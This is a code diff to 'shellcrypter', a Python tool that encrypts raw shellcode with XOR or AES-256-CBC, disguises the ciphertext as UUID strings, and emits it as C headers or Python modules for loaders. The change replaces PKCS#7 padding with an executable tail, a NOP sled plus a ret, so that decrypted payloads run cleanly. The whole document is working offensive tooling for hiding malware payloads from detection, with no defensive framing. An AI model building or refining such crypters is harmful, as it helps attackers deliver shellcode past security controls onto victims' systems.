@@ -6,11 +6,12 @@ prologue), obfuscates the ciphertext, and emits the result as a C header, a
 Python module, or raw bytes.
 
 Algorithms: repeating-key XOR (obfuscation-grade, not cryptographically
-secure) and AES-256-CBC with PKCS#7 padding. Obfuscation (UUID packing)
+secure) and AES-256-CBC (raw, no padding). Obfuscation (UUID packing)
 applies to C output only.
 
 Pipeline:
-    shellcode.bin [+] prologue -> encrypt -> obfuscate (C only) -> emit
+    shellcode.bin [+] prologue -> pad with executable tail -> encrypt
+    -> obfuscate (C only) -> emit
 """
 from __future__ import annotations
 
@@ -25,13 +26,16 @@ import tempfile
 from dataclasses import dataclass
 from datetime import datetime, timezone
 from itertools import cycle
+from math import lcm
 from pathlib import Path
 
 BYTES_PER_LINE = 16
 
 ALGORITHMS = ("xor", "aes256")
 MODES = ("c", "python", "raw")
-OBFUSCATIONS = ("uuid",)
+# Encoding name -> block size in bytes; drives pre-encryption alignment.
+# Future rows are one-line additions: "ipv4": 4, "ipv6": 16, "mac": 6.
+OBFUSCATIONS = {"uuid": 16}
 
 ALGORITHM_LABELS = {
     "xor": "xor (repeating-key)",
@@ -116,26 +120,23 @@ def xor_encrypt(data: bytes, key: bytes) -> bytes:
     return bytes(byte ^ key_byte for byte, key_byte in zip(data, cycle(key)))
 
 
-def _pkcs7_pad(data: bytes, block: int = 16) -> bytes:
-    """Pads data to a multiple of block with PKCS#7 padding."""
-    n = block - len(data) % block
-    return data + bytes([n]) * n
-
-
 def aes256_cbc_encrypt(data: bytes, key: bytes, iv: bytes) -> bytes:
-    """AES-256-CBC encrypt with PKCS#7 padding.
+    """AES-256-CBC encrypt, raw — no padding.
+
+    ``data`` MUST already be a 16-byte multiple (guaranteed by
+    ``build_payload``'s executable tail).
 
     Args:
-        data: The plaintext payload.
+        data: The plaintext payload; len(data) % 16 == 0.
         key: The 32-byte AES-256 key.
         iv: The 16-byte initialization vector.
 
     Returns:
-        bytes: Ciphertext, always a multiple of 16 bytes.
+        bytes: Ciphertext, same length as data.
     """
     from Crypto.Cipher import AES  # lazy: xor-only users need no pycryptodome
 
-    return AES.new(key, AES.MODE_CBC, iv).encrypt(_pkcs7_pad(data))
+    return AES.new(key, AES.MODE_CBC, iv).encrypt(data)
 
 
 def generate_key(nbytes: int = 32) -> bytes:
@@ -206,9 +207,8 @@ def _unpack_uuid(uuid: str) -> bytes:
 def pack_uuid_blocks(ciphertext: bytes) -> tuple[list[str], int]:
     """Packs 16-byte ciphertext blocks as UUID strings — no padding.
 
-    The ciphertext must already be a 16-byte multiple: aes256 ciphertext
-    always is (PKCS#7); a shorter xor payload raises instead of being padded,
-    because padding bytes would live inside the executed blob.
+    The ciphertext is already a 16-byte multiple: build_payload pre-aligned
+    the plaintext with the executable tail before encryption.
 
     Returns:
         (uuids, uuid_count) with uuid_count == len(ciphertext) // 16.
@@ -313,6 +313,18 @@ def _load_prologue(prologue: Path | None) -> bytes:
 
 # -------------------------------------------------------------------- pipeline
 
+def _shellcode_tail(blob_len: int, align: int) -> bytes:
+    """Executable tail: NOP sled + ``ret`` (0xC3), always at least the ret.
+
+    Sits INSIDE the encrypted blob: the C-side decrypt (flags=0, no
+    BCRYPT_BLOCK_PADDING) yields exactly this blob — no PKCS#7 anywhere.
+    A shellcode that runs past its end slides the NOPs into a clean thread
+    return. Total blob length becomes blob_len + n + 1 ≡ 0 (mod align).
+    """
+    n = (align - (blob_len + 1) % align) % align
+    return b"\x90" * n + b"\xc3"
+
+
 _ENCRYPT_DISPATCH = {
     "xor": lambda data, key, iv: xor_encrypt(data, key),
     "aes256": aes256_cbc_encrypt,
@@ -331,8 +343,9 @@ class PayloadResult:
     algorithm: str
     obfuscate: str | None
     prologue: bytes
-    plaintext: bytes          # prologue + shellcode (exact, pre-encryption)
-    ciphertext: bytes         # exact, pre-padding
+    plaintext: bytes         # prologue + shellcode + executable tail (exact, pre-encryption)
+    shellcode_len: int       # original shellcode length (excludes prologue and tail)
+    ciphertext: bytes         # exact
     key: bytes                # full key, minted per build; both algorithms
     key_text: bytes           # aes256 first half; b"" for xor
     key_rdata: bytes          # aes256 second half, pre-masked k2 ^ k1; b"" for xor
@@ -351,9 +364,14 @@ def build_payload(shellcode: Path, algorithm: str,
     """Encrypts (and optionally obfuscates) one shellcode payload.
 
     Validates the input, loads the prologue (prepended before encryption),
-    encrypts with the selected algorithm, and applies obfuscation when asked.
-    The key is ALWAYS minted per build via generate_key(32) — never accepted
-    as an input.
+    appends the executable tail, encrypts with the selected algorithm, and
+    applies obfuscation when asked. The key is ALWAYS minted per build via
+    generate_key(32) — never accepted as an input.
+
+    ``plaintext = prologue + shellcode + executable tail`` (NOP sled + ret).
+    Alignment is unconditional: the plaintext is padded to
+    ``L = lcm(16, OBFUSCATIONS[obfuscate])`` (16 minimum) BEFORE encryption —
+    no PKCS#7 anywhere; the tail IS the padding and is safe to execute.
 
     Args:
         shellcode: Path to the raw shellcode file (must exist, be a file, be non-empty).
@@ -373,9 +391,13 @@ def build_payload(shellcode: Path, algorithm: str,
         raise ValueError(f"Unknown obfuscation '{obfuscate}' (choose from {', '.join(OBFUSCATIONS)})")
     shellcode = validate_input_path(shellcode)
     shellcode_bytes = shellcode.read_bytes()
+    shellcode_len = len(shellcode_bytes)
 
     prologue_bytes = _load_prologue(prologue)
-    plaintext = prologue_bytes + shellcode_bytes
+    align = lcm(16, OBFUSCATIONS[obfuscate]) if obfuscate is not None else 16
+    blob = prologue_bytes + shellcode_bytes
+    blob += _shellcode_tail(len(blob), align)
+    plaintext = blob
 
     key = generate_key(32)
     if algorithm == "xor":
@@ -398,6 +420,7 @@ def build_payload(shellcode: Path, algorithm: str,
         obfuscate=obfuscate,
         prologue=prologue_bytes,
         plaintext=plaintext,
+        shellcode_len=shellcode_len,
         ciphertext=ciphertext,
         key=key,
         key_text=key_text,
@@ -448,7 +471,11 @@ def emit_c_header(result: PayloadResult) -> str:
     """Emits the C header for a PayloadResult (all four shapes: aes/xor x uuid/none).
 
     Line 1 is hardcoded: ``/* Generated by shellcrypter.``"""
-    chunks: list[str] = ["\n".join(_c_comment(result)), ""]
+    chunks: list[str] = [
+        "\n".join(_c_comment(result)),
+        f"#define SC_SHELLCODE_LEN {result.shellcode_len}",
+        "",
+    ]
 
     if result.obfuscate == "uuid":
         chunks.append(f"#define SC_UUID_COUNT {result.uuid_count}")
@@ -509,6 +536,7 @@ def emit_python_module(result: PayloadResult) -> str:
         lines.append(f"{name}_LEN = {len(data)}")
     if result.prologue:
         lines.append(f"SC_PROLOGUE_LEN = {len(result.prologue)}")
+    lines.append(f"SC_SHELLCODE_LEN = {result.shellcode_len}")
     return "\n".join(lines) + "\n"
 
 
@@ -541,6 +569,7 @@ def _emit_raw_meta(result: PayloadResult) -> str:
             f'# C: const char* iv = "{iv_lit}";',
             f'# Python: bytearray(b"{iv_lit}")',
         ]
+    lines.append(f"# SC_SHELLCODE_LEN: {result.shellcode_len}")
     if result.prologue:
         lines.append(f"# SC_PROLOGUE_LEN: {len(result.prologue)}")
     return "\n".join(lines) + "\n"
@@ -567,12 +596,18 @@ def _verify_header(header_text: str, result: PayloadResult) -> None:
     """Parse-based roundtrip check of an emitted C header against a PayloadResult.
 
     Recombines the key FROM THE EMITTED HALVES (aes) or reads sc_key (xor),
-    decrypts, strips PKCS#7 (aes), and compares against the original shellcode.
+    decrypts (raw CBC — no PKCS#7 anywhere) and compares against the original
+    shellcode. The decrypted blob = prologue + shellcode + tail.
 
     Raises:
         ValueError: On any count/length/array mismatch or decryption mismatch.
     """
-    shellcode = result.plaintext[len(result.prologue):]
+    shellcode = result.plaintext[
+        len(result.prologue):len(result.prologue) + result.shellcode_len]
+
+    m_sl = re.search(r"#define SC_SHELLCODE_LEN (\d+)", header_text)
+    if not m_sl or int(m_sl.group(1)) != result.shellcode_len:
+        raise ValueError("SC_SHELLCODE_LEN mismatch against built payload")
 
     if result.obfuscate == "uuid":
         uuids = re.findall(UUID_STRING_RE, header_text)
@@ -610,16 +645,12 @@ def _verify_header(header_text: str, result: PayloadResult) -> None:
         iv = _read_array(header_text, "sc_iv")
         key = key_text + bytes(a ^ b for a, b in zip(key_text, key_rdata))
         plain = _aes_decrypt(ciphertext, key, iv)
-        plain = plain[:-plain[-1]]  # strip PKCS#7
     else:
         sc_key = _read_array(header_text, "sc_key")
         plain = xor_encrypt(ciphertext, sc_key)
 
-    if result.obfuscate == "uuid" and result.algorithm == "xor":
-        end = len(result.prologue) + len(result.ciphertext)
-        if plain[len(result.prologue):end] != shellcode:
-            raise ValueError("roundtrip mismatch: decrypted payload differs from original input")
-    elif plain[len(result.prologue):] != shellcode:
+    end = len(result.prologue) + result.shellcode_len
+    if plain[len(result.prologue):end] != shellcode:
         raise ValueError("roundtrip mismatch: decrypted payload differs from original input")
 
 
